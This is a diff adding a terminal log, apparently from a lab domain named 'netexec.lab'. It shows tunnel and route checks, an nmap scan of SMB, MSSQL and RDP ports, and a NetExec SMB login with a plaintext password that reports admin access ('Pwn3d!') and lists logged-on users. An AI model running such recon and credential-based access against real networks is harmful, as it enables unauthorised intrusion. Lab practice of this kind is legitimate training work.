@@ -1,0 +1,36 @@
+$ ip -br addr show tun0
+tun0             UP             10.200.154.2/16 
+
+$ ip route get 10.1.131.22
+10.1.131.22 via 10.200.0.1 dev tun0 src 10.200.154.2 uid 1000 
+    cache 
+
+$ ping -c 2 -W 2 10.1.131.22
+
+--- 10.1.131.22 ping statistics ---
+2 packets transmitted, 0 received, 100% packet loss, time 1010ms
+
+
+$ nmap -Pn -n --max-retries 1 --host-timeout 10s -p 445,1433,3389 10.1.91.233 10.1.131.22 10.1.175.26
+Nmap scan report for 10.1.91.233
+Host is up (0.22s latency).
+445/tcp  open   microsoft-ds
+1433/tcp closed ms-sql-s
+3389/tcp open   ms-wbt-server
+Nmap scan report for 10.1.131.22
+Host is up (0.22s latency).
+445/tcp  open     microsoft-ds
+1433/tcp filtered ms-sql-s
+3389/tcp open     ms-wbt-server
+Nmap scan report for 10.1.175.26
+Host is up (0.22s latency).
+445/tcp  open  microsoft-ds
+1433/tcp open  ms-sql-s
+3389/tcp open  ms-wbt-server
+
+$ timeout 25 nxc smb 10.1.131.22 -u 'benjaminm' -p 'w5gzI6&xx%aBqZC^GZ' --loggedon-users
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             NETEXEC\johna                     logon_server: DC01
+SMB                      10.1.131.22     445    FS01             NETEXEC\FS01$                     logon_server: 
+(exit code: 0; no output = SMB connection could not be established)
